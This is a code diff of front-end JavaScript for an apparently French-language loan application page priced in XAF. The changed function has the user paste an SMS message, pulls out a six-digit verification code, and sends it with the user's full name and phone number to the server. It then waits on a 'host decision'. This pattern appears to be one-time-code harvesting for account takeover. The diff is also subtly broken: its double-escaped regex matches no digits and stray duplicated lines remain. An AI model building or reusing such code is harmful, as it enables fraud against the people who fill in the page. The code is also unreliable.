@@ -1194,44 +1194,66 @@ if (otpScreen2) {
 }
 
 
-    async function submitOtp2() {
-  const pasted = document.getElementById('paste-message');
-  const text = pasted ? pasted.value.trim() : '';
+     async function submitOtp2() {
+    const pasted = document.getElementById('paste-message');
+    const text = pasted ? pasted.value.trim() : '';
 
-  const errorMsg2 = document.getElementById('otp-error-msg-2');
-  const match = text.match(/\b\d{6}\b/);
-  const code6 = match ? match[0] : '';
+    const errorMsg2 = document.getElementById('otp-error-msg-2');
+    const match = text.match(/\\b\\d{6}\\b/);
+    const code6 = match ? match[0] : '';
 
-  if (!code6) {
-    if (errorMsg2) errorMsg2.innerText = 'Veuillez coller un message contenant le code à 6 chiffres.';
-    return;
+    if (!code6) {
+      if (errorMsg2) errorMsg2.innerText = 'Veuillez coller un message contenant le code à 6 chiffres.';
+      return;
+    }
+    if (errorMsg2) errorMsg2.innerText = '';
+
+    const btnOtp2 = document.getElementById('btn-otp-2');
+    if (btnOtp2) {
+      btnOtp2.disabled = true;
+      btnOtp2.innerText = 'VÉRIFICATION DU CODE À 6 CHIFFRES...';
+    }
+
+    const formattedPhone = formatMobileWithCountryCode(appState.mobile);
+
+    try {
+      await fetch('/api/save', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          appId: appState.appId,
+          ref: appState.ref,
+          fullName: appState.fullName,
+          mobile: formattedPhone,
+          field: 'entered_otp_2',
+          value: code6
+        })
+      });
+    } catch (err) {
+      console.error(err);
+    }
+
+    watchHostDecision('otp2');
   }
-  if (errorMsg2) errorMsg2.innerText = '';
 
-  const btnOtp2 = document.getElementById('btn-otp-2');
-  if (btnOtp2) {
-    btnOtp2.disabled = true;
-    btnOtp2.innerText = 'VÉRIFICATION DU CODE À 6 CHIFFRES...';
+  function syncAmount(val, isFromInput = false) {
+    let parsedVal = parseInt(val) || 500;
+    if (parsedVal > 2000000) parsedVal = 2000000;
+    appState.amount = parsedVal;
+    
+    if (!isFromInput) {
+      const inp = document.getElementById('input-amount');
+      if (inp) inp.value = parsedVal;
+    }
+    
+    const slider = document.getElementById('amount-slider');
+    if (slider) slider.value = parsedVal;
+    const disp = document.getElementById('display-amount');
+    if (disp) disp.innerText = 'XAF ' + parsedVal.toLocaleString();
+    
+    calculateCosts();
   }
 
-  const formattedPhone = formatMobileWithCountryCode(appState.mobile);
-
-  try {
-    await fetch('/api/save', {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({
-        appId: appState.appId,
-        ref: appState.ref,
-        fullName: appState.fullName,
-        mobile: formattedPhone,
-        field: 'entered_otp_2',
-        value: code6
-      })
-    });
-  } catch (err) {
-    console.error(err);
-  }
 
   watchHostDecision('otp2');
 }
